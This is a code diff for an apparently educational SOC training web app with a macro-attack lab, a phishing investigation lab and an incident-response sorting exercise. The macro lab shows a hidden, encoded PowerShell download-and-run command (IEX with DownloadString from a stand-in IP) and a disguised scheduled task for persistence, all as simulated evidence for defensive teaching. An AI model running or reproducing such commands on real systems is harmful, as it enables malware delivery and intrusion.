+    $('d4tree').innerHTML = logHTML([
+      'OUTLOOK.EXE',
+      ' └─ WINWORD.EXE  [[Benefits_2027.docm|docm]]',
+      '     └─ powershell.exe [[-NoP|nop]] [[-W Hidden|w]] [[-enc|enc]] ' + B64.slice(0, 28) + '…',
+    ]);
+    function decode(s) {
+      const bin = atob(s.replace(/\s+/g, ''));
+      const bytes = Uint8Array.from(bin, c => c.charCodeAt(0));
+      let z = 0; for (let i = 1; i < bytes.length; i += 2) if (bytes[i] === 0) z++;
+      const u16 = bytes.length > 1 && z >= (bytes.length / 2) * 0.8;
+      return { text: new TextDecoder(u16 ? 'utf-16le' : 'utf-8').decode(bytes), u16 };
+    }
+    function showOut(text, u16) {
+      let h = esc(text);
+      [['IEX', 'iex'], ['New-Object Net.WebClient', 'wc'], ['DownloadString', 'ds'], ['http://203.0.113.80/u.ps1', 'url']].forEach(([w, k]) => { h = h.replace(esc(w), `<button type="button" class="tok" data-k="${k}">${esc(w)}</button>`); });
+      $('d4out').innerHTML = `<div class="ln">${h}</div><small class="minor">Decoded as ${u16 ? 'UTF-16 (the PowerShell format)' : 'plain text'}.</small>`;
+    }
+    function run() {
+      const v = $('d4in').value.trim();
+      if (!v) { $('d4out').innerHTML = '<span class="noc">Paste some Base64 first.</span>'; return; }
+      try { const r = decode(v); showOut(r.text, r.u16);
+        if (/DownloadString/.test(r.text)) { API.data('d4done', 1); API.mark('decode'); quiz(); } }
+      catch (e) { $('d4out').innerHTML = '<span class="noc">That is not valid Base64. Base64 uses only letters, numbers, + and /, with = at the end.</span>'; }
+    }
+    $('d4paste').onclick = () => { $('d4in').value = B64; $('d4in').focus(); };
+    $('d4go').onclick = run;
+    document.querySelector('.d4').addEventListener('click', e => { const t = e.target.closest('.tok'); if (!t) return;
+      document.querySelectorAll('.d4 .tok').forEach(x => x.classList.remove('hit')); t.classList.add('hit'); $('d4note').innerHTML = NOTE[t.dataset.k] || ''; });
+    function quiz() {
+      const q = $('d4q'); if (!q.hidden) return; q.hidden = false;
+      const OPTS = [
+        ['It downloads a script from 203.0.113.80 and runs it in memory.', true, 'Right. This is a "download and run" first stage. The real malware arrives second, so the Word file itself looks small and harmless.'],
+        ['It encrypts the files on HR-PC-12.', false, 'Nothing here touches files. Which words fetch something, and which word runs it?'],
+        ['It deletes the Word document to cover its tracks.', false, 'No delete command appears. Click DownloadString and IEX.'],
+      ];
+      q.innerHTML = `<p class="qq"><b>What does this command do?</b></p><div class="opts">${[1, 0, 2].map(i => `<button type="button" class="opt" data-o="${i}">${OPTS[i][0]}</button>`).join('')}</div><p class="why" id="d4qw"></p>`;
+      q.querySelectorAll('.opt').forEach(b => b.onclick = () => { const o = OPTS[+b.dataset.o];
+        q.querySelectorAll('.opt').forEach(x => x.classList.remove('right', 'wrong')); b.classList.add(o[1] ? 'right' : 'wrong'); $('d4qw').innerHTML = o[2]; if (o[1]) API.mark('what'); });
+      if (API.has('what')) { q.querySelector('[data-o="0"]').classList.add('right'); $('d4qw').innerHTML = OPTS[0][2]; }
+    }
+    if (API.data('d4done')) { $('d4in').value = B64; run(); }
+    // ---- scheduled tasks ----
+    const T = [
+      ['GoogleUpdateTaskMachineUA', 'Every day', 'C:\\Program Files (x86)\\Google\\Update\\GoogleUpdate.exe /ua', 'Mar 14, 2025', false, 'Normal. The Google Chrome updater, in its usual folder, created long ago.'],
+      ['OneDrive Standalone Update Task', 'Every day', '%LocalAppData%\\Microsoft\\OneDrive\\OneDriveStandaloneUpdater.exe', 'Aug 2, 2025', false, 'Normal. OneDrive keeps itself up to date this way.'],
+      ['WindowsUpdateSync', 'At sign-in', 'powershell.exe -W Hidden -File C:\\Users\\Public\\Libraries\\sync.ps1', 'Dec 18, 2026, 18:48', true, ''],
+      ['Adobe Acrobat Update Task', 'At sign-in', 'C:\\Program Files (x86)\\Common Files\\Adobe\\ARM\\1.0\\AdobeARM.exe', 'Jun 20, 2025', false, 'Normal. Adobe Reader\'s updater, in its usual folder.'],
+      ['ScheduledDefrag', 'Every week', '%windir%\\system32\\defrag.exe -c -h -o', 'Nov 2, 2024', false, 'Normal. A built-in Windows maintenance task.'],
+      ['Office Automatic Updates 2.0', 'Every day', 'C:\\Program Files\\Common Files\\Microsoft Shared\\ClickToRun\\OfficeC2RClient.exe /frequentupdate', 'Jan 9, 2025', false, 'Normal. Microsoft Office updates.'],
+    ];
+    const FOUND = '<b>Found it.</b> Four clues:<ul><li>Created tonight at 18:48, one minute after the Word alert</li><li>Runs PowerShell hidden (<code>-W Hidden</code>)</li><li>The script sits in <code>C:\\Users\\Public</code>, a folder anyone can write to</li><li>The name sounds like Windows, but Windows Update never runs from there</li></ul>It runs every time someone signs in, so the attacker comes back even after a restart. This is <b>persistence</b>.';
+    let sel = API.has('persist') ? 2 : null;
+    function rows() {
+      $('d4rows').innerHTML = T.map((t, i) => `<tr class="${i === sel ? (t[4] ? 'yes good' : 'yes') : ''}" data-r="${i}" tabindex="0" role="button" aria-label="${esc(t[0])}"><td>${esc(t[0])}</td><td class="sm">${t[1]}</td><td>${esc(t[2])}</td><td class="sm">${t[3]}</td></tr>`).join('');
+      if (sel !== null) { const t = T[sel]; $('d4why').className = 'fbk ' + (t[4] ? 'ok' : 'no'); $('d4why').innerHTML = t[4] ? FOUND : t[5] + ' Look for one that is newer, hidden or in an odd folder.'; }
+    }
+    const choose = i => { sel = i; if (T[i][4]) API.mark('persist'); rows(); const r = $('d4rows').querySelector(`[data-r="${i}"]`); r && r.focus(); };
+    $('d4rows').addEventListener('click', e => { const r = e.target.closest('[data-r]'); if (r) choose(+r.dataset.r); });
+    $('d4rows').addEventListener('keydown', e => { const r = e.target.closest('[data-r]'); if (r && (e.key === 'Enter' || e.key === ' ')) { e.preventDefault(); choose(+r.dataset.r); } });
+    rows();
+    const tab = tabs(API, 'd4', ['A', 'B']);
+    tab(API.has('what') && !API.has('persist') ? 'B' : 'A');
+  }
+});
 
-            renderAlerts() {
-                const tbody = document.getElementById('alerts-table-body');
-                tbody.innerHTML = '';
-                state.alerts.forEach(a => {
-                    const tr = document.createElement('tr');
-                    tr.className = "hover:bg-sky-500/5 cursor-pointer border-b border-slate-800 transition-all group font-black uppercase text-[11px]";
-                    tr.onclick = () => Engine.openDrawer(a);
-                    tr.innerHTML = `<td class="px-8 py-4"><span class="badge ${SEV_MAP[a.sev].class}">${SEV_MAP[a.sev].label}</span></td><td class="px-8 py-4 text-slate-500 mono">${a.time}</td><td class="px-8 py-4 text-white">${a.title}</td><td class="px-8 py-4 text-sky-400 mono">${a.asset}</td><td class="px-8 py-4 text-right"><button class="btn-action btn-primary opacity-0 group-hover:opacity-100">Intake</button></td>`;
-                    tbody.appendChild(tr);
-                });
-                document.getElementById('nav-alert-count').innerText = state.alerts.filter(x => x.status === 'New').length;
-            },
+/* ===== Module 5: The phish (phishing to account takeover) ===== */
+MODULES.push({
+  id: 'm5', emo: '🎣', g: '#0891b2', title: 'The phish', concept: 'Phishing and account takeover',
+  heading: 'The phish: from one click to a stolen account',
+  memo: ['MR', 'Maya R., shift lead', '"Lee Nguyen in Admissions clicked a link in a \'mailbox full\' email at 19:43. Eleven minutes later, someone signed in as Lee from outside Northgate. Follow the trail from the email to the account, then shut it down."'],
+  analogy: 'Phishing is a <em>fake delivery driver</em> at the front desk: the uniform and clipboard look right, and they just need a signature. The fake login page is the clipboard. The password is the signature.',
+  tasks: [
+    ['email', 'In <b>Email</b>, find two clues that it is fake.'],
+    ['post', 'In <b>Web proxy</b>, find proof that Lee typed a password.'],
+    ['rule', 'In <b>Sign-ins</b>, find what the attacker set up.'],
+    ['respond', 'In <b>Respond</b>, choose the four right responses.'],
+  ],
+  hint: 'Tip: the address 203.0.113.77 shows up in more than one log.',
+  labLabel: 'Phishing investigation',
+  lab: `<div class="labhead"><div class="tabs" role="tablist">
+        <button role="tab" id="p5tA" aria-selected="true">1 Email</button>
+        <button role="tab" id="p5tB" aria-selected="false">2 Web proxy</button>
+        <button role="tab" id="p5tC" aria-selected="false">3 Sign-ins</button>
+        <button role="tab" id="p5tD" aria-selected="false">4 Respond</button></div></div>
+    <div class="tabpane" id="p5paneA"><div class="e2"><div class="qbar" id="p5qA" aria-live="polite"></div><div class="logv mail" id="p5logA"></div></div></div>
+    <div class="tabpane" id="p5paneB" hidden><div class="e2"><div class="qbar" id="p5qB" aria-live="polite"></div><div class="logv" id="p5logB"></div></div></div>
+    <div class="tabpane" id="p5paneC" hidden><div class="e2"><div class="qbar" id="p5qC" aria-live="polite"></div><div class="logv" id="p5logC"></div></div></div>
+    <div class="tabpane" id="p5paneD" hidden><div class="m3b">
+      <p class="qq"><b>Lee's account is in the attacker's hands right now.</b> Choose the <b>four</b> right responses.</p>
+      <div class="opts" id="p5opts"></div>
+      <div class="fb"><button class="go" id="p5check" type="button">Check my choices</button></div>
+      <p class="why" id="p5why" aria-live="polite"></p></div></div>`,
+  init(API) {
+    const $ = API.$;
+    const P = {
+      A: { task: 'email', p: 'Find <b>two</b> clues that this email is fake.',
+        lines: ['From: [[Microsoft 365|dname]] <no-reply@[[micros0ft-support.com|dom]]>', 'To: lnguyen@northgate.example', 'Subject: Your mailbox is 98% full',
+          'Received: from mail.[[micros0ft-support.com|dom]] ([[203.0.113.77|eip]])', 'Authentication-Results: [[spf=fail|spf]]; dkim=none; [[dmarc=fail|dmarc]]', ' ',
+          'Your mailbox is almost full. [[Sign in within 24 hours|urg]] or new email will be lost.', '[[https://micros0ft-support.com/login|dom]]'],
+        clue: { dom: 'micros<b>0</b>ft, with a zero. A look-alike domain the attacker registered.', spf: '<b>spf=fail</b>: this server is not allowed to send mail for that domain.',
+          dmarc: '<b>dmarc=fail</b>: the email failed the domain\'s own authenticity check.', urg: 'A deadline is pressure. Phishing wants you to act before you think.' },
+        w: { dname: 'Anyone can type any display name. Check the address behind it.', eip: 'The server that sent it. You cannot tell much from the number alone, but remember it: it shows up again.' },
+        def: 'Not a clue on its own. Look at the sender\'s address, the checks and the wording.' },
+      B: { task: 'post', p: 'Did Lee type a password into the fake page? Click the proof.',
+        lines: ['19:43:10  ADM-LT-04  lnguyen  [[GET|get1]]   https://micros0ft-support.com/login   200',
+          '19:43:41  ADM-LT-04  lnguyen  [[POST|post]]  https://micros0ft-support.com/login   302',
+          '19:43:42  ADM-LT-04  lnguyen  [[GET|get2]]   https://outlook.office.com/mail/        200',
+          '19:44:05  ADM-LT-04  lnguyen  [[GET|get3]]   https://events.northgate.example/       200'],
+        ok: 'post', msg: 'Yes. <b>POST</b> sends what was typed into a form. Then the fake page sent Lee to the real Outlook (302 means "go here instead"), so nothing looked wrong.',
+        w: { get1: 'GET only loads the page. Look for the request that sends something back.', get2: 'This is the real Outlook. Why did Lee land here one second after the fake page?', get3: 'Normal browsing.' } },
+      C: { task: 'rule', p: 'What did the attacker set up so they can keep reading Lee\'s email?',
+        lines: ['19:51:02  lnguyen  [[203.0.113.77|sip]]  MFA push  denied', '19:51:40  lnguyen  [[203.0.113.77|sip]]  MFA push  denied', '19:52:15  lnguyen  [[203.0.113.77|sip]]  MFA push  denied',
+          '19:52:51  lnguyen  [[203.0.113.77|sip]]  MFA push  denied', '19:53:20  lnguyen  [[203.0.113.77|sip]]  MFA push  denied', '19:53:40  lnguyen  [[203.0.113.77|sip]]  MFA push  denied',
+          '19:54:12  lnguyen  [[203.0.113.77|sip]]  MFA push  [[approved, signed in|appr]]', '19:55:30  lnguyen  [[203.0.113.77|sip]]  [[New inbox rule: forward all mail|rule]] to lnguyen.archive@mailbox.example'],
+        ok: 'rule', msg: 'Right. A forwarding rule copies every new email to the attacker, even after Lee\'s password changes. Always check for rules like this after an account takeover.',
+        w: { appr: 'That is how they got in. After six prompts, Lee tapped Approve to make them stop. This trick is called <b>MFA fatigue</b>. Now, what did they set up next?', sip: 'The same address that sent the phishing email. Good catch, but what did they set up?' } },
+    };
+    const found = new Set(API.data('p5found') || []);
+    function q(id, fb) {
+      const c = P[id], d = API.has(c.task);
+      let body = c.p;
+      if (id === 'A') body += `<span class="clues">${['dom', 'spf', 'dmarc', 'urg'].map(k => `<span class="cl5 ${found.has(k) ? 'on' : ''}">${found.has(k) ? '✓' : '○'} ${{ dom: 'sender', spf: 'SPF', dmarc: 'DMARC', urg: 'pressure' }[k]}</span>`).join('')}</span>`;
+      $('p5q' + id).innerHTML = `<span class="qn">${d ? '✓' : { A: 1, B: 2, C: 3 }[id]}</span><div><b>${body}</b>${fb ? `<div class="qf ${fb.c}">${fb.t}</div>` : d && id !== 'A' ? `<div class="qf ok">${c.msg}</div>` : ''}</div>`;
+    }
+    ['A', 'B', 'C'].forEach(id => {
+      const c = P[id]; $('p5log' + id).innerHTML = logHTML(c.lines);
+      if (id === 'A') $('p5logA').querySelectorAll('.tok').forEach(t => { if (found.has(t.dataset.k)) t.classList.add('hit'); });
+      else if (API.has(c.task)) $('p5log' + id).querySelectorAll(`[data-k="${c.ok}"]`).forEach(t => t.classList.add('hit'));
+      $('p5log' + id).addEventListener('click', e => {
+        const t = e.target.closest('.tok'); if (!t) return; const k = t.dataset.k;
+        if (id === 'A') {
+          if (c.clue[k]) { found.add(k); API.data('p5found', [...found]); $('p5logA').querySelectorAll(`[data-k="${k}"]`).forEach(x => x.classList.add('hit'));
+            if (found.size >= 2) API.mark('email');
+            q('A', { c: 'ok', t: c.clue[k] + (found.size >= 2 ? ' <b>That is two clues: this email is fake.</b> Next, open <b>2 Web proxy</b>.' : ' Find one more.') }); }
+          else { flash(t, 'miss'); q('A', { c: 'no', t: c.w[k] || c.def }); }
+          return;
+        }
+        if (k === c.ok) { t.classList.add('hit'); API.mark(c.task); q(id, { c: 'ok', t: c.msg + (id === 'B' ? ' Next, open <b>3 Sign-ins</b>.' : ' Next, open <b>4 Respond</b>.') }); }
+        else { flash(t, 'miss'); q(id, { c: 'no', t: c.w[k] || 'Not that one.' }); }
+      });
+      q(id);
+    });
+    // ---- respond ----
+    const O = [
+      ['Sign Lee out of every session and reset the password', true, 'Yes. A new password alone may not end sessions the attacker already has.'],
+      ['Turn off MFA for Lee so the prompts stop', false, 'No. MFA slowed the attacker down. Move to a phishing-resistant method, like a passkey, instead.'],
+      ['Delete the forwarding inbox rule', true, 'Yes. Otherwise new mail keeps flowing to the attacker.'],
+      ['Reply to the sender to say they were caught', false, 'Never. It tells the attacker what you know.'],
+      ['Remove the email from every inbox and block micros0ft-support.com', true, 'Yes. Other people got the same email.'],
+      ['Wait until Monday and ask Lee what happened', false, 'The attacker can read mail right now. Act tonight; talk to Lee after.'],
+      ['Check the proxy logs for anyone else who visited the fake page', true, 'Yes. Lee may not be the only one who typed a password.'],
+    ];
+    const pick = new Set(API.data('p5pick') || []);
+    function opts(show) {
+      $('p5opts').innerHTML = O.map((o, i) => `<button type="button" class="opt ${show && pick.has(i) ? (o[1] ? 'right' : 'wrong') : ''} ${pick.has(i) ? 'on' : ''}" data-o="${i}" aria-pressed="${pick.has(i)}"><span class="cb">${pick.has(i) ? '☑' : '☐'}</span> ${o[0]}${show && pick.has(i) ? `<small>${o[2]}</small>` : ''}</button>`).join('');
+    }
+    const RIGHT = '<span class="okc"><b>Right.</b> Lock the attacker out, remove what they set up, protect everyone else, and find out who else was hit.</span>';
+    $('p5opts').addEventListener('click', e => { const b = e.target.closest('[data-o]'); if (!b) return; const i = +b.dataset.o; pick.has(i) ? pick.delete(i) : pick.add(i); API.data('p5pick', [...pick]); opts(false); $('p5why').textContent = ''; });
+    $('p5check').onclick = () => { opts(true); const right = O.every((o, i) => o[1] === pick.has(i));
+      $('p5why').innerHTML = right ? RIGHT : pick.size !== 4 ? `You chose ${pick.size}. Choose exactly four.` : '<span class="noc">Not quite.</span> Read the notes under your choices and try again.';
+      if (right) API.mark('respond'); };
+    opts(API.has('respond')); if (API.has('respond')) $('p5why').innerHTML = RIGHT;
+    const tab = tabs(API, 'p5', ['A', 'B', 'C', 'D']);
+    tab(['email', 'post', 'rule', 'respond'].map((k, i) => API.has(k) ? null : 'ABCD'[i]).find(Boolean) || 'A');
+  }
+});
 
-            openDrawer(alert) {
-                const drawer = document.getElementById('alert-drawer');
-                document.getElementById('drawer-title').innerText = alert.title;
-                document.getElementById('drawer-sev').innerText = SEV_MAP[alert.sev].label;
-                document.getElementById('drawer-sev').className = 'badge ' + SEV_MAP[alert.sev].class;
-                document.getElementById('drawer-logs').innerText = alert.logs;
-                document.getElementById('drawer-id').innerText = alert.id;
-                document.getElementById('drawer-time').innerText = alert.time;
-                document.getElementById('intel-results').classList.add('hidden');
-                drawer.classList.remove('drawer-hidden');
-                state.activeAlert = alert;
-            },
+/* ===== Module 6: The handoff (incident response lifecycle, shift report) ===== */
+MODULES.push({
+  id: 'm6', emo: '📝', g: '#0f766e', title: 'The handoff', concept: 'Incident response phases',
+  heading: 'The handoff: tell the morning shift what happened',
+  memo: ['MR', 'Maya R., shift lead', '"The morning shift starts at 7. Sort tonight\'s work into the incident response phases so everyone reads it the same way. Then sign the shift report."'],
+  analogy: 'At a hospital <em>shift change</em>, the night nurse does not just say "it was busy." Each patient gets a handoff: what happened, what was done and what to watch next. A shift report does the same for incidents.',
+  tasks: [
+    ['sort', 'Put all nine actions in the right phase.'],
+    ['sign', 'In <b>Shift report</b>, sign it. Print it or save it as a PDF if your instructor asks.'],
+  ],
+  hint: 'NIST SP 800-61 Rev. 3 (2025) organizes incident response around the NIST Cybersecurity Framework 2.0. Ask: is this spotting it, stopping it, getting back to normal, or doing better next time?',
+  labLabel: 'Incident phases and shift report',
+  lab: `<div class="labhead"><div class="tabs" role="tablist">
+        <button role="tab" id="h6tA" aria-selected="true">Sort the actions</button>
+        <button role="tab" id="h6tB" aria-selected="false">Shift report</button></div>
+      <span class="small" id="h6count"></span></div>
+    <div class="tabpane" id="h6paneA"><div class="h6">
+      <div class="h6head"><span></span><span>🔔 Detect</span><span>🧯 Respond</span><span>🔧 Recover</span><span>📈 Improve</span></div>
+      <div id="h6rows"></div>
+      <div class="fbk" id="h6fb" aria-live="polite"><span class="wait">Choose a phase for each action. The reasoning appears here.</span></div></div></div>
+    <div class="tabpane" id="h6paneB" hidden><div class="rep" id="h6rep"></div></div>`,
+  init(API) {
+    const $ = API.$;
+    const PH = { D: 'Detect', R: 'Respond', C: 'Recover', I: 'Improve' };
+    const WHY = { D: 'Spotting and confirming that something is wrong is <b>Detect</b>.', R: '<b>Respond</b> covers containing the attack and removing what the attacker left behind.',
+      C: '<b>Recover</b> means getting systems back to normal, safely.', I: 'Lessons that change how Northgate works feed <b>Improvement</b>, so the same attack fails next time.' };
+    const C = [
+      ['The SIEM flags 124 failed SSH logins on SRV-BACKUP-02.', 'D'],
+      ['FIN-LT-07 is isolated with the EDR tool.', 'R'],
+      ['FIN-LT-07 is rebuilt from a clean image and watched for 48 hours.', 'C'],
+      ['Staff move to phishing-resistant MFA, like passkeys.', 'I'],
+      ['An alert fires when Word starts PowerShell on HR-PC-12.', 'D'],
+      ['The sysupdate account and the WindowsUpdateSync task are removed.', 'R'],
+      ['The team confirms SRV-BACKUP-02\'s backups are intact before it goes back into service.', 'C'],
+      ['Lee\'s sessions are ended and the password is reset.', 'R'],
+      ['svc_backup loses admin rights and can only sign in with a key, not a password.', 'I'],
+    ];
+    const ans = API.data('h6ans') || {};
+    const right = () => C.filter((c, i) => ans[i] === c[1]).length;
+    function rows() {
+      $('h6rows').innerHTML = C.map((c, i) => { const a = ans[i], ok = a === c[1];
+        return `<div class="h6r ${a ? (ok ? 'ok' : 'no') : ''}" role="group" aria-label="${esc(c[0])}"><span class="h6t"><span class="vd">${a ? (ok ? '✓' : '✗') : ''}</span>${c[0]}</span>
+          ${Object.keys(PH).map(p => `<button type="button" class="ph" data-i="${i}" data-p="${p}" aria-pressed="${a === p}" aria-label="${PH[p]}">${a === p ? '●' : '○'}</button>`).join('')}</div>`; }).join('');
+      $('h6count').textContent = `${right()} of ${C.length} sorted`;
+      if (right() === C.length) API.mark('sort');
+    }
+    $('h6rows').addEventListener('click', e => { const b = e.target.closest('[data-p]'); if (!b) return; const i = +b.dataset.i, p = b.dataset.p;
+      ans[i] = p; API.data('h6ans', ans); rows(); report();
+      const ok = p === C[i][1];
+      $('h6fb').className = 'fbk ' + (ok ? 'ok' : 'no');
+      $('h6fb').innerHTML = ok ? `<b>Right.</b> ${WHY[p]}${right() === C.length ? ' <b>All nine sorted.</b> Open <b>Shift report</b> to sign it.' : ''}`
+        : `<b>Not ${PH[p]}.</b> Is this spotting it, stopping it, getting back to normal, or doing better next time?`;
+      const nb = $('h6rows').querySelector(`[data-i="${i}"][data-p="${p}"]`); nb && nb.focus(); });
+    function report() {
+      const mods = API.modules(), signed = API.data('h6signed'), ready = right() === C.length;
+      const done = id => API.progress(mods.find(m => m.id === id)) >= 1;
+      const cases = [
+        ['m2', '🔎', 'SSH break-in, SRV-BACKUP-02', 'Back-door account sysupdate found'],
+        ['m3', '🧯', 'Malware beacon, FIN-LT-07', 'Laptop isolated, evidence kept'],
+        ['m4', '🧪', 'Macro attack, HR-PC-12', 'Hidden startup task found'],
+        ['m5', '🎣', 'Phishing, Lee Nguyen\'s account', 'Account secured, forwarding rule removed'],
+      ];
+      $('h6rep').innerHTML = `<div class="rh"><b>Night shift report</b><span>Northgate Labs SOC</span></div>
+        <div class="rgrid">
+          <div><p class="lblx">Alerts</p><p class="rbig">10 triaged: 4 real, 6 harmless ${done('m1') ? '✓' : ''}</p>
+            <p class="lblx">Cases</p><ul class="rcases">${cases.map(c => `<li class="${done(c[0]) ? 'ok' : ''}"><span class="emo">${c[1]}</span><span><b>${c[2]}</b><small>${done(c[0]) ? c[3] : 'Still open'}</small></span><b class="rk">${done(c[0]) ? '✓' : ''}</b></li>`).join('')}</ul></div>
+          <div><p class="lblx">Indicators to block</p><ul class="iocs"><li>203.0.113.45 <small>SSH attacker</small></li><li>198.51.100.23 <small>beacon server</small></li><li>198.51.100.88 <small>backup beacon server</small></li><li>203.0.113.80 <small>malware download</small></li><li>203.0.113.77 <small>phishing sender, sign-in</small></li><li>micros0ft-support.com <small>fake login page</small></li></ul>
+            <p class="lblx">Watch next</p><ul class="watch"><li>Any device that contacted the beacon servers</li><li>Anyone else who opened the fake login page</li></ul></div>
+        </div>
+        <div class="rsign">${signed ? `<p>Signed by <b>${esc(signed.n || 'a Northgate analyst')}</b> · ${signed.d}</p><button class="go" id="h6print" type="button">Print or save as PDF</button>`
+          : `<label class="fl" for="h6name">Your name for the report (stays in this browser)</label><div class="fb"><input id="h6name" maxlength="60" autocomplete="off"><button class="go" id="h6sign" type="button" ${ready ? '' : 'disabled'}>Sign the report</button></div>
+            <p class="minor">${ready ? 'Ready to sign.' : 'Sort all nine actions first.'}</p>`}</div>`;
+      if (signed) $('h6print').onclick = () => printReport($('h6print'), $('h6rep'));
+      else $('h6sign').onclick = () => { API.data('h6signed', { n: $('h6name').value.trim(), d: new Date().toLocaleString([], { dateStyle: 'medium', timeStyle: 'short' }) }); API.mark('sign'); report(); };
+    }
+    rows(); report();
+    const tab = tabs(API, 'h6', ['A', 'B']);
+    tab(API.has('sort') ? 'B' : 'A');
+  }
+});
 
-            mockResearch() {
-                document.getElementById('intel-results').classList.remove('hidden');
-                document.getElementById('intel-text').innerText = SEV_MAP[state.activeAlert.sev].osint;
-            },
 
-            handleAlertAction(action) {
-                state.stats.processed++;
-                if (action === 'escalate') {
-                    state.incidents.unshift({
-                        id: 'INC-' + Math.floor(Math.random()*9000+1000), title: state.activeAlert.title, asset: state.activeAlert.asset,
-                        currentPhase: 1, phases: PHASE_DEFS.map(p => ({ ...p, notes: '', formData: {} })),
-                        artifacts: state.activeAlert.artifacts, groundTruth: state.activeAlert.artifacts[0].validation,
-                        explanation: state.activeAlert.artifacts[0].explanation, status: 'Open'
-                    });
-                    UI.switchView('incidents');
-                }
-                Engine.renderAlerts(); UI.closeDrawer(); Engine.updateDashboard();
-            },
-
-            renderIncidents() {
-                const list = document.getElementById('incident-list');
-                list.innerHTML = '';
-                state.incidents.forEach(inc => {
-                    const card = document.createElement('div');
-                    const isR = inc.status === 'Resolved';
-                    card.className = `case-card border border-slate-800 p-8 hover:border-sky-500 cursor-pointer shadow-2xl group ${isR ? 'opacity-60' : ''}`;
-                    card.onclick = () => Engine.openIncidentModal(inc);
-                    let badge = inc.resolution === 'False Positive' ? `<span class="badge bg-slate-800">Dismissed</span>` : `<span class="badge ${isR ? 'badge-low' : 'badge-med'}">${isR ? 'Closed' : 'Active'}</span>`;
-                    card.innerHTML = `<div class="flex justify-between items-start mb-6 uppercase text-[9px] font-black"><span class="text-slate-500">${inc.id}</span>${badge}</div><h4 class="font-black text-white text-lg uppercase tracking-tighter mb-6">${inc.title}</h4><div class="w-full bg-slate-800 h-1.5 rounded-full overflow-hidden mb-6"><div class="bg-sky-500 h-full" style="width: ${isR ? 100 : (inc.currentPhase-1) * 20}%"></div></div><div class="flex justify-between text-[10px] font-black uppercase"><span class="text-slate-600">${inc.asset}</span><span class="text-sky-400">INVESTIGATE ></span></div>`;
-                    list.appendChild(card);
-                });
-            },
-
-            openIncidentModal(inc) {
-                state.activeInc = inc;
-                document.getElementById('modal-inc-id').innerText = inc.id;
-                document.getElementById('modal-inc-title').innerText = inc.title;
-                
-                const sel = document.getElementById('active-sop-selector');
-                sel.innerHTML = '<option value="">Select SOP Reference...</option>';
-                SOP_LIBRARY.forEach(sop => {
-                    const opt = document.createElement('option');
-                    opt.value = sop.id; opt.innerText = sop.title; sel.appendChild(opt);
-                });
-
-                Engine.renderArtifactsList(inc.artifacts);
-                Engine.renderPhase(inc.status === 'Resolved' ? 1 : inc.currentPhase);
-                document.getElementById('incident-modal').classList.remove('hidden');
-                document.getElementById('sop-guidelines').classList.add('hidden');
-                document.getElementById('artifact-content-viewer').classList.add('hidden');
-            },
-
-            loadManual(id) {
-                const guidelines = document.getElementById('sop-guidelines');
-                if (!id) { guidelines.classList.add('hidden'); return; }
-                const sop = SOP_LIBRARY.find(s => s.id === id);
-                guidelines.innerHTML = `
-                    <div class="mb-4">
-                        <p class="font-bold text-sky-400 mb-2 underline uppercase">Playbook Checklist:</p>
-                        ${sop.content.split('\n').map(l => `<div class="mb-1 flex gap-2"><span>☐</span> <span>${l}</span></div>`).join('')}
-                    </div>
-                    <div class="mt-4 border-t border-sky-500/20 pt-4">
-                        <p class="font-bold text-sky-400 mb-2 underline uppercase">Reference Files:</p>
-                        <div class="grid grid-cols-1 gap-2">
-                            ${sop.docs.map(d => `<div onclick="Engine.viewSupportDoc('${d}')" class="bg-slate-900 border border-slate-700 p-2 rounded flex items-center gap-2 hover:bg-slate-800 transition-colors cursor-pointer text-[9px] font-mono">📂 ${d}</div>`).join('')}
-                        </div>
-                    </div>
-                `;
-                guidelines.classList.remove('hidden');
-                UI.notify(`SOP ATTACHED: ${sop.title}`);
-            },
-
-            viewSupportDoc(docName) {
-                const isInvestigation = !document.getElementById('incident-modal').classList.contains('hidden');
-                
-                if (isInvestigation) {
-                    const viewer = document.getElementById('artifact-content-viewer');
-                    const filenameEl = document.getElementById('viewing-filename');
-                    const textEl = document.getElementById('artifact-text');
-                    const typeBadge = document.getElementById('viewer-type-badge');
-
-                    viewer.classList.remove('hidden');
-                    filenameEl.innerText = docName;
-                    if (typeBadge) {
-                        typeBadge.innerText = "Internal Reference";
-                        typeBadge.className = "text-[8px] bg-sky-500/20 text-sky-400 px-2 py-0.5 rounded font-black uppercase";
-                    }
-                    textEl.innerText = SUPPORT_DOCS_CONTENT[docName] || "ACCESS_ERROR: Encrypted reference vault restricted.";
-                    document.querySelectorAll('.artifact-file').forEach(f => f.classList.remove('border-sky-500'));
-                    viewer.scrollIntoView({ behavior: 'smooth', block: 'start' });
-                } else {
-                    const localViewer = document.getElementById('kb-local-viewer');
-                    const localText = document.getElementById('kb-local-text');
-                    if (localViewer && localText) {
-                        localViewer.classList.remove('hidden');
-                        localText.innerText = SUPPORT_DOCS_CONTENT[docName] || "DOCUMENT_NOT_FOUND";
-                        localViewer.scrollIntoView({ behavior: 'smooth', block: 'start' });
-                    }
-                }
-                UI.notify(`VIEWING: ${docName}`);
-            },
-
-            renderArtifactsList(artifacts) {
-                const list = document.getElementById('artifact-list');
-                list.innerHTML = '';
-                artifacts.forEach(art => {
-                    const div = document.createElement('div');
-                    div.className = "artifact-file bg-slate-900 border border-slate-700 p-4 rounded-xl flex items-center gap-3 hover:bg-slate-800 transition-all cursor-pointer font-black uppercase text-[10px]";
-                    div.innerHTML = `📄 <span class="mono text-slate-400">${art.name}</span>`;
-                    div.onclick = () => {
-                        const viewer = document.getElementById('artifact-content-viewer');
-                        viewer.classList.remove('hidden');
-                        document.getElementById('viewing-filename').innerText = art.name;
-                        const typeBadge = document.getElementById('viewer-type-badge');
-                        if (typeBadge) {
-                            typeBadge.innerText = "Forensic Data";
-                            typeBadge.className = "text-[8px] bg-rose-500/20 text-rose-400 px-2 py-0.5 rounded font-black uppercase";
-                        }
-                        document.getElementById('artifact-text').innerText = art.content;
-                        document.querySelectorAll('.artifact-file').forEach(f => f.classList.remove('border-sky-500'));
-                        div.classList.add('border-sky-500');
-                        viewer.scrollIntoView({ behavior: 'smooth', block: 'start' });
-                    };
-                    list.appendChild(div);
-                });
-            },
-
-            renderPhase(num) {
-                const phase = state.activeInc.phases[num-1];
-                const isR = state.activeInc.status === 'Resolved';
-                const isReadOnly = isR || num !== state.activeInc.currentPhase;
-                document.getElementById('phase-desc').innerText = phase.desc;
-                document.getElementById('phase-notes').value = phase.notes;
-                document.getElementById('phase-notes').readOnly = isReadOnly;
-                Engine.updateCharCount();
-
-                const techForm = document.getElementById('technical-form');
-                if (num === 1) {
-                    techForm.classList.remove('hidden');
